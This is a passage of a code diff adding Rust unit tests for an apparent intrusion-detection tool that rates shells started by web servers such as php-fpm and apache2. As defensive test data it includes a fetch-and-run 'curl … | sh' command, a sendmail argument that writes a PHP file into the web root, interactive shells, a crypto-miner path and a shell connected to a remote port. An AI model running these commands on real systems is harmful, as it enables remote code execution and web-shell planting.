+        assert_eq!(sev(&other, &fpm, &cfg), Severity::Critical);
+        // Known to have run something else than the listed commands.
+        let mut ran = named(60, 50, "sh", "");
+        ran.shell = Some(Box::new(tripvex_common::ShellStart {
+            ended_after: "/usr/bin/id".into(),
+            ..Default::default()
+        }));
+        assert_eq!(sev(&ran, &fpm, &cfg), Severity::Critical);
+        // Known only to have run the mail program: PHP's mail(), if PHP
+        // started it itself.
+        let mut mail = named(60, 50, "sh", "");
+        mail.shell = Some(Box::new(tripvex_common::ShellStart {
+            ended_after: shells::SENDMAIL.into(),
+            ..Default::default()
+        }));
+        let none = Config::default();
+        assert_eq!(sev(&mail, &fpm, &none), Severity::High);
+        assert_eq!(sev(&mail, &nginx, &none), Severity::Critical);
+        let helper = named(55, 50, "helper", "helper");
+        let f = evaluate(&mail, &[&helper, &fpm], &none);
+        assert_eq!(f[0].severity, Severity::Critical, "not PHP itself");
+        let mut long = named(60, 50, "sh", "sh -c /usr/bin/convert xxxxxxxxxxxxx");
+        long.shell = Some(Default::default());
+        assert_eq!(sev(&long, &fpm, &cfg), Severity::Critical);
+        let mut blanked = started(60, 50, &["", "", ""]);
+        blanked.cmdline.clear();
+        let f = evaluate(&blanked, &[&fpm], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+    }
+
+    #[test]
+    fn php_mail_does_not_contain_without_any_setting() {
+        let cfg = Config::default();
+        let web = named(50, 1, "apache2", "/usr/sbin/apache2 -k start");
+        let mail = ["sh", "-c", "/usr/sbin/sendmail -t -i"];
+        let f = evaluate(&started(60, 50, &mail), &[&web], &cfg);
+        assert_eq!(rules(&f), ["proc.service_shell_allowed"]);
+        let write = ["sh", "-c", "/usr/sbin/sendmail -t -i -X/var/www/html/x.php"];
+        let f = evaluate(&started(60, 50, &write), &[&web], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+        // Started by a shell the web server started: not mail().
+        let outer = started(60, 50, &["sh", "-c", "x"]);
+        let f = evaluate(&started(70, 60, &mail), &[&outer, &web], &cfg);
+        assert_eq!(rules(&f), ["proc.service_shell"]);
+        assert_eq!(f[0].severity, Severity::Critical);
+    }
+
+    /// An allowed command is no cover: what its shell starts is judged as if
+    /// the service had started it.
+    #[test]
+    fn nothing_is_allowed_by_inheritance() {
+        let cfg = allowing("php-fpm", "/opt/app/report.sh", "exact");
+        let fpm = named(50, 1, "php-fpm", "php-fpm: pool www");
+        let ok = started(60, 50, &["sh", "-c", "/opt/app/report.sh"]);
+        for argv in [&["sh", "-c", "id"][..], &["sh"], &["sh", "-i"]] {
+            let f = evaluate(&started(70, 60, argv), &[&ok, &fpm], &cfg);
+            assert_eq!(rules(&f), ["proc.service_shell"], "{:?}", argv);
+            assert_eq!(f[0].severity, Severity::Critical);
+        }
+        // Also when the allowed shell is still there above the script it ran.
+        let script = p(
+            65,
+            60,
+            "report.sh",
+            "/usr/bin/dash",
+            "/bin/sh /opt/app/report.sh",
+        );
+        let inner = started(70, 65, &["sh", "-c", "id"]);
+        let f = evaluate(&inner, &[&script, &ok, &fpm], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+        assert_eq!(f[0].evidence["service"], "php-fpm");
+        let elsewhere = named(50, 1, "nginx", "nginx: worker process");
+        assert!(evaluate(&inner, &[&script, &ok, &elsewhere], &cfg).is_empty());
+        // Each other rule sees the shell and its children as ever.
+        let cfg = allowing("php-fpm", "curl http://203.0.113.5/x | sh", "exact");
+        let f = evaluate(
+            &started(60, 50, &["sh", "-c", "curl http://203.0.113.5/x | sh"]),
+            &[&fpm],
+            &cfg,
+        );
+        assert_eq!(rules(&f), ["proc.service_shell_allowed", "proc.lolbin"]);
+        let miner = p(70, 60, "xmrig", "/tmp/xmrig", "xmrig");
+        let f = evaluate(&miner, &[&ok, &fpm], &cfg);
+        assert!(fires(&f, "proc.attack_tool"));
+        if !cfg!(windows) {
+            assert!(fires(&f, "proc.suspicious_path"));
+        }
+        // On a connection to someone else, whatever it was given to do.
+        let mut m = ProcMon::default();
+        let c = Captured {
+            opened: false,
+            p: started(60, 50, &["sh", "-c", "/opt/app/report.sh"]),
+            ancestors: vec![fpm],
+            program: None,
+            socket: Some("198.51.100.7:9001".into()),
+        };
+        let cfg = allowing("php-fpm", "/opt/app/report.sh", "exact");
+        let f = m.scan_with(&cfg, &mut [], &[c], |_| None);
+        assert_eq!(
+            rules(&f),
+            ["proc.service_shell_allowed", "proc.socket_shell"]
+        );
+    }
+
+    #[test]
+    fn the_alert_shows_what_to_paste() {
+        let fpm = named(50, 1, "php-fpm8.2", "php-fpm: pool www");
+        let argv = ["sh", "-c", "/usr/bin/convert 'a b.jpg' c.png"];
+        let f = evaluate(&started(60, 50, &argv), &[&fpm], &Config::default());
+        assert_eq!(f[0].evidence["command"], argv[2]);
+        let step = f[0].next_steps.last().unwrap();
+        assert!(step.starts_with("Only if you know"), "{}", step);
+        assert!(step.contains("[[allow.service_shells]]\nservice = \"php-fpm8.2\""));
+        // Notifications cut a step at 300 characters.
+        assert!(step.len() <= 300, "{}", step.len());
+        assert!(f[0].next_steps[0].starts_with("Read the shell's command line"));
+        // Pasted as it is, it allows this and nothing else.
+        let cfg = Config::parse(&f[0].evidence["allow_entry"]).unwrap();
+        let again = evaluate(&started(61, 50, &argv), &[&fpm], &cfg);
+        assert_eq!(rules(&again), ["proc.service_shell_allowed"]);
+        // A long one is not shown cut in half.
+        let long = format!("/usr/bin/convert {}", "x".repeat(400));
+        let f = evaluate(&started(60, 50, &["sh", "-c", &long]), &[&fpm], &cfg);
+        assert!(f[0].next_steps.last().unwrap().contains("`allow_entry`"));
+        // Nothing to paste for an intruder's shell.
+        let f = evaluate(&started(60, 50, &["sh", "-i"]), &[&fpm], &cfg);
+        assert!(!f[0].evidence.contains_key("allow_entry"));
+        let step = f[0].next_steps.last().unwrap();
+        assert!(step.starts_with("This shell cannot be allow-listed"));
+    }
+
+    #[test]
+    fn allowed_commands_are_reported_once_an_hour() {
+        let mut m = ProcMon::default();
+        let t = std::time::Instant::now();
+        let hour = ALLOWED_AGAIN;
+        let f = |by: &str| Finding::new(shells::ALLOWED_RULE, Severity::Low, "x").key(by);
+        let other = Finding::new("proc.service_shell", Severity::Critical, "y");
+        assert_eq!(m.quieten(vec![f("a"), f("b"), f("a")], t).len(), 2);
+        for _ in 0..1000 {
+            let out = m.quieten(vec![f("a"), other.clone()], t + hour / 2);
+            assert_eq!(rules(&out), ["proc.service_shell"], "never held back");
+        }
+        let out = m.quieten(vec![f("a"), f("b")], t + hour);
+        assert_eq!(out[0].evidence["times_since_last_report"], "1001");
+        assert!(!out[1].evidence.contains_key("times_since_last_report"));
+        assert_eq!(m.allowed_shells.len(), 2);
+    }
+
+    /// The mail shell's own fork, seen before it runs the mail program.
+    #[test]
+    fn a_shell_and_its_fork_are_one() {
+        let cfg = Config::default();
+        let fpm = named(50, 1, "php-fpm8.2", "php-fpm: pool www");
+        let args = ["sh", "-c", "--", "/usr/sbin/sendmail -t -i"];
+        let (mail, fork) = (started(60, 50, &args), started(61, 60, &args));
+        assert_eq!(
+            rules(&evaluate(&mail, &[&fpm], &cfg)),
+            [shells::ALLOWED_RULE]
+        );
+        assert!(evaluate(&fork, &[&mail, &fpm], &cfg).is_empty());
+        // Of a shell that is not allowed, the first is still reported.
+        let args = ["sh", "-c", "id"];
+        let (bad, fork) = (started(60, 50, &args), started(61, 60, &args));
+        assert_eq!(
+            evaluate(&bad, &[&fpm], &cfg)[0].severity,
+            Severity::Critical
+        );
+        assert!(evaluate(&fork, &[&bad, &fpm], &cfg).is_empty());
+        // Another command is another shell.
+        let f = evaluate(&started(61, 60, &["sh", "-c", "id"]), &[&mail, &fpm], &cfg);
+        assert_eq!(f[0].severity, Severity::Critical);
+    }
+
+    #[test]
+    fn a_program_on_an_overlay_is_one() {
+        let mut d = Doubles::default();
+        let mut told = |l: &[(u32, u64, &str)]| -> Vec<bool> {
+            l.iter()
+                .map(|(p, dev, path)| !d.second(*p, *dev, path))
+                .collect()
+        };
+        let sh = "/usr/bin/dash";
+        // Another process in between, then the same shell once more.
+        let l = [
+            (7, 1, sh),
+            (8, 1, sh),
+            (7, 2, sh),
+            (8, 2, sh),
+            (7, 1, sh),
+            (7, 2, sh),
+        ];
+        assert_eq!(told(&l), [true, true, false, false, true, false]);
+        // On an ordinary disk nothing is doubled: each one counts.
+        assert_eq!(told(&[(9, 1, sh), (9, 1, sh), (9, 1, sh)]), [true; 3]);
+        assert_eq!(told(&[(10, 1, sh), (10, 2, "/usr/bin/id")]), [true; 2]);
+    }
+
+    /// Two sources report each shell. None may get lost over that, whichever
+    /// of the two could read it.
+    #[test]
+    fn a_shell_reported_twice_is_one() {
+        let c = |opened: bool, start: u64, argv: Option<&[&str]>| Captured {
+            opened,
+            p: ProcInfo {
+                start,
+                ..argv.map_or(named(60, 50, "sh", ""), |a| self::started(60, 50, a))
+            },
+            ancestors: vec![],
+            program: None,
+            socket: None,
+        };
+        let argv = |l: Vec<Captured>| -> Vec<String> {
+            let of = |c: &Captured| c.p.shell.as_ref().map_or("?".into(), |s| s.argv.join(" "));
+            l.iter().map(of).collect()
+        };
+        let (a, b): (&[&str], &[&str]) = (&["sh", "-c", "a"], &["sh", "-c", "b"]);
+        let one = |l: Vec<Captured>, old: &[Captured]| argv(one_report_each(l, old));
+        let (f, n) = (true, false);
+        assert_eq!(
+            one(vec![c(f, 1, Some(a)), c(n, 1, Some(a))], &[]),
+            ["sh -c a"]
+        );
+        assert_eq!(one(vec![c(f, 1, None), c(n, 1, Some(a))], &[]), ["sh -c a"]);
+        assert_eq!(one(vec![c(n, 1, Some(a)), c(f, 1, None)], &[]), ["sh -c a"]);
+        assert_eq!(one(vec![c(f, 1, None), c(n, 1, None)], &[]), ["?"]);
+        // The second in the next pass; it is news only if it could be read.
+        assert!(one(vec![c(n, 1, Some(a))], &[c(f, 1, Some(a))]).is_empty());
+        assert!(one(vec![c(n, 1, None)], &[c(f, 1, Some(a))]).is_empty());
+        assert_eq!(one(vec![c(n, 1, Some(a))], &[c(f, 1, None)]), ["sh -c a"]);
+        // One shell that turned into another, and one never read.
+        let all = vec![
+            c(f, 1, Some(a)),
+            c(n, 1, Some(a)),
+            c(f, 1, Some(b)),
+            c(n, 1, Some(b)),
+        ];
+        assert_eq!(one(all, &[]), ["sh -c a", "sh -c b"]);
+        let all = vec![
+            c(f, 1, Some(a)),
+            c(n, 1, Some(a)),
+            c(f, 1, None),
+            c(n, 1, None),
+        ];
+        assert_eq!(one(all, &[]), ["sh -c a", "?"]);
+        let all = vec![c(f, 1, Some(a)), c(f, 1, None)];
+        assert_eq!(one(all, &[]), ["sh -c a", "?"], "one source, two shells");
+        // Read before a library was loaded, and after.
+        let mut late = c(n, 1, Some(a));
+        late.p
+            .shell
+            .as_mut()
+            .unwrap()
+            .env
+            .push("the library /srv/x".into());
+        for l in [
+            vec![c(f, 1, Some(a)), late.clone()],
+            vec![late.clone(), c(f, 1, Some(a))],
+        ] {
+            let kept = one_report_each(l, &[]);
+            assert_eq!(kept.len(), 1);
+            assert_eq!(kept[0].p.shell.as_ref().unwrap().env.len(), 1);
+        }
+        assert_eq!(one(vec![late.clone()], &[c(f, 1, Some(a))]).len(), 1);
+        late.opened = true;
+        assert!(one(vec![c(n, 1, Some(a))], &[late]).is_empty());
+        // Another process with the same id, and other programs.
+        assert_eq!(one(vec![c(f, 1, None), c(n, 2, None)], &[]), ["?", "?"]);
+        let mut id = c(n, 1, None);
+        id.p.name = "id".into();
+        assert_eq!(one(vec![id.clone(), id], &[]).len(), 2);
+    }
+
+    #[test]
+    fn a_fork_is_told_from_a_program() {
+        assert!(ended("7 (a) Z) Z 1 7"));
+        assert!(!ended("7 (a) Z) S 1 7") && !ended("7 (Z"));
+        let stat = |flags| format!("7 (a) b) S 1 7 7 0 -1 {} 0 0 0", flags);
+        assert!(forked_only(&stat(4_194_368)));
+        assert!(!forked_only(&stat(4_194_304)));
+        assert!(!forked_only("7 (a"));
+    }
+
+    #[test]
+    fn the_trail_remembers_what_a_process_opened_last() {
+        let mut t = Trail::default();
+        let script = || Some(("/srv/x.sh".to_string(), "/bin/sh".to_string()));
+        assert_eq!(t.note(7, 1, None), None);
+        assert_eq!(t.note(7, 1, script()), Some(None));
+        assert_eq!(t.note(7, 1, None), Some(script()));
+        assert_eq!(t.note(7, 1, None), Some(None), "once");
+        assert_eq!(t.note(7, 2, None), None, "another process, same pid");
+        for pid in 100..1000 {
+            t.note(pid, 1, None);
+        }
+        assert_eq!(t.0.len(), 256);
+    }
+
     #[test]
     fn databases_spawning_shells_are_high() {
         let cfg = Config::default();
@@ -2531,6 +3426,7 @@ mod socket_tests {
             cmdline: cmd.into(),
             user: "www-data".into(),
             start: pid as u64 * 10,
+            shell: None,
         }
     }
 
@@ -2644,6 +3540,7 @@ mod socket_tests {
         };
         let sh = proc(301, 300, "sh", "sh -c id");
         let c = Captured {
+            opened: false,
             p: sh.clone(),
             ancestors: vec![php.clone()],
             program: Some((1, 2, "sh".into())),
@@ -2665,6 +3562,7 @@ mod socket_tests {
             1
         );
         let with_socket = Captured {
+            opened: false,
             socket: Some("198.51.100.7:9001".into()),
             ..c
         };
